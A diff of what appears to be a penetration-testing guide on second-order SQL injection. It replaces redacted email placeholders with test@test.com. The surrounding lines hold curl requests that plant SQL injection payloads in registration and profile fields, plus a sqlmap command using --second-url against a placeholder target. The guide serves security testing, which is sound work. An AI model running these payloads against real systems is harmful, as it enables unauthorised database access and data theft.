@@ -41,14 +41,14 @@ description: Detect and exploit second-order SQL injection vulnerabilities where
 
 # Register a user with SQL injection in the username
 curl -X POST http://target.com/register \
-  -d "username=admin'--&password=test123&email=<EMAIL-REDACTED>"
+  -d "username=admin'--&password=test123&email=test@test.com"
 ```
 
 ### Step 2 — Inject Payloads via Storage Points
 ```bash
 # Store SQL injection payload in username during registration
 curl -X POST http://target.com/register \
-  -d "username=test' OR '1'='1'--&password=Test1234&email=<EMAIL-REDACTED>"
+  -d "username=test' OR '1'='1'--&password=Test1234&email=test@test.com"
 
 # Store injection in profile fields
 curl -X POST http://target.com/api/profile \
@@ -91,7 +91,7 @@ curl -H "Cookie: session=ADMIN_TOKEN" "http://target.com/admin/reports?type=user
 # SQLMap with --second-url for second-order injection
 # Store payload at registration, trigger at profile page
 sqlmap -u "http://target.com/register" \
-  --data="username=*&password=test&email=<EMAIL-REDACTED>" \
+  --data="username=*&password=test&email=test@test.com" \
   --second-url="http://target.com/profile" \
   --cookie="session=AUTH_TOKEN" \
   --batch --dbs
